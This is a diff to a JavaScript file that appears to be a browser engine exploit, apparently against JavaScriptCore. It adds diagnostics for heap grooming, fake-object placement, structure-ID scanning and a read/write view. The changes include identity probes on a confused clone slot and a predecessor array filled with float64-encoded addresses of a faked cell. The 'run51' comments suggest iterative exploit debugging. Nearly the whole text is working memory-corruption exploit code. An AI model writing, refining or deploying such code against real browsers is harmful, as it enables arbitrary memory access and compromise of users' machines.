@@ -234,7 +234,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-9";
+const REVISION = "slopkit-core-10";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -521,6 +521,10 @@ function findUint8Structure(candidate) {
   } catch (_) {}
 
   let firstTag = "?";
+  let samples = "";
+  let sampleCount = 0;
+  let nonObjectProtos = 0;
+  const objectProto = Object.prototype;
   for (let sid = low; sid <= high; ++sid) {
     fakeHost.q0 = headerNumber(sid, 0, 0x28, 0x06, 0x01);
     if (sid === low) {
@@ -528,17 +532,39 @@ function findUint8Structure(candidate) {
         firstTag = ({}).toString.call(candidate);
       } catch (_) {}
     }
+    // run51: a scan that never changes the prototype proves nothing on its
+    // own -- a candidate that is not the faked cell cannot be steered at all.
+    // Sampling the class and own-property count over the range separates
+    // "structure IDs live in a different range" from "the rewrite is dead".
+    if (sampleCount < 12 && (sid === low || (sid & 0x1ff) === 0)) {
+      let tag = "?";
+      let names = -1;
+      try {
+        tag = String(({}).toString.call(candidate)).slice(8, -1);
+      } catch (error) {
+        tag = "!" + (error && error.name ? error.name : "?");
+      }
+      try {
+        names = Object.getOwnPropertyNames(candidate).length;
+      } catch (error) {
+        names = "!";
+      }
+      samples += `0x${sid.toString(16)}:${tag}:${names};`;
+      sampleCount++;
+    }
     let proto;
     try {
       proto = Object.getPrototypeOf(candidate);
     } catch (_) {
       continue;
     }
+    if (proto !== objectProto) nonObjectProtos++;
     if (proto === Uint8Array.prototype) {
       emit(
         "U8-STRUCTURE-FOUND",
         `sid=0x${sid.toString(16)}-scanned=${sid - low}` +
-          `-from=${String(firstTag).slice(0, 20)}`,
+          `-from=${String(firstTag).slice(0, 20)}` +
+          `-nonobj=${nonObjectProtos}-samples=${samples}`,
       );
       return sid;
     }
@@ -546,7 +572,8 @@ function findUint8Structure(candidate) {
   emit(
     "U8-STRUCTURE-MISS",
     `range=0x${low.toString(16)}..0x${high.toString(16)}` +
-      `-first=${String(firstTag).slice(0, 20)}`,
+      `-first=${String(firstTag).slice(0, 20)}` +
+      `-nonobj=${nonObjectProtos}-samples=${samples}`,
   );
   return 0;
 }
@@ -556,6 +583,68 @@ function emit(tag, detail) {
   try {
     onEvent(tag, detail === undefined ? "" : String(detail), attemptNumber);
   } catch {}
+}
+
+// run51: when the header reads back as zeros there are two unrelated causes --
+// the clone slot really points at our faked cell, or it points at some ordinary
+// object from the deserializer. Naming the object is what tells them apart, so
+// compare the candidate against every tracked object first (pure pointer
+// compares, nothing is dereferenced).
+function candidateIdentityLine(candidate) {
+  const probes = [
+    ["ref", referenceTarget],
+    ["lenword", lengthWord],
+    ["tview", targetView],
+    ["tbuf", targetBuffer],
+    ["mirror", rwMirror],
+    ["anchor", anchorElement],
+    ["markA", markerObjectA],
+    ["markB", markerObjectB],
+    ["guardA", holderGuardA],
+    ["guardB", holderGuardB],
+    ["native", nativeTarget],
+  ];
+  let hits = "";
+  for (let i = 0; i < probes.length; ++i) {
+    if (candidate === probes[i][1]) hits += probes[i][0] + ",";
+  }
+  return hits === "" ? "none" : hits.slice(0, -1);
+}
+
+// If the candidate really is the cell at fakeAddress, then reading its own
+// properties reads the inline slots that follow q0: the first property of the
+// fake structure lands on q2 (== rwView) and the second on q3 (== lengthWord).
+// A hit is therefore proof that the confused slot points at our object.
+function candidateSlotLine(candidate) {
+  try {
+    const names = Object.getOwnPropertyNames(candidate);
+    let hits = "";
+    const upto = Math.min(names.length, 6);
+    for (let i = 0; i < upto; ++i) {
+      let value;
+      try {
+        value = candidate[names[i]];
+      } catch (_) {
+        continue;
+      }
+      if (value === rwView) hits += "V";
+      else if (value === lengthWord) hits += "L";
+      else if (value === targetHolder) hits += "T";
+      else if (value === fakeHost) hits += "H";
+    }
+    return `${names.length}:${hits === "" ? "-" : hits}`;
+  } catch (error) {
+    return "!" + (error && error.name ? error.name : "?");
+  }
+}
+
+function candidateShapeLine(candidate) {
+  try {
+    const names = Object.getOwnPropertyNames(candidate);
+    return names.length === 0 ? "none" : names.slice(0, 5).join("|");
+  } catch (error) {
+    return "!" + (error && error.name ? error.name : "?");
+  }
 }
 
 function checkCarrierIdentity(candidate) {
@@ -1187,6 +1276,9 @@ function loadHistoryCritical() {
             `-v0=${typeof candidate[0]}` +
             `-bpe=${candidate.BYTES_PER_ELEMENT}` +
             `-tag=${({}).toString.call(candidate)}` +
+            `-id=${candidateIdentityLine(candidate)}` +
+            `-slot=${candidateSlotLine(candidate)}` +
+            `-shape=${candidateShapeLine(candidate)}` +
             `-host=${fakeHost === null ? "null" : "ok"}` +
             `-host-q2=${fakeHost !== null && fakeHost.q2 === rwView}` +
             `-host-q3=${fakeHost !== null && fakeHost.q3 === lengthWord}`,
@@ -1454,8 +1546,17 @@ function runGroomAndLoad() {
       buffer(GUARD_SIZE),          // [5] guard  — kept alive
     ];
     // Predecessor: Array in JSValue Gigacage, contiguous with finalHole.
-    // buildPredecessorString fills Array with fakeAddress encoded as float64.
-    const predecessor = buildPredecessorString(fakeAddress);
+    // buildPredecessorString fills Array with the confused slot's target
+    // encoded as float64.
+    //
+    // run51: on the first attempt fill it with targetHolder's *real* address
+    // instead. Catching the clone's duplicate slot pointing at that object
+    // proves that the predecessor butterfly really does feed the clone; when
+    // it does not, the zero header has nothing to do with structure IDs and
+    // everything to do with placement.
+    const probeTarget = attemptNumber === 1;
+    const predecessorFill = probeTarget ? targetAddress : fakeAddress;
+    const predecessor = buildPredecessorString(predecessorFill);
     holes.push(buffer(FINAL_HOLE_SIZE)); // [6] finalHole — freed, tracking buf lands here
 
     keepAlive[keepIndex++] = holes[1]; // separator2
@@ -1464,7 +1565,9 @@ function runGroomAndLoad() {
     keepAlive[keepIndex++] = predecessorStr; // predecessor (kept alive)
     emit(
       "PREDECESSOR-FILLED",
-      `qwords=${PREDECESSOR_SIZE / 8}` + `-fake=${hex(fakeAddress)}`,
+      `qwords=${PREDECESSOR_SIZE / 8}` +
+        `-fill=${hex(predecessorFill)}` +
+        `-probe=${probeTarget ? "target" : "fake"}`,
     );
 
     criticalBarrier(fakeAddress, targetAddress);
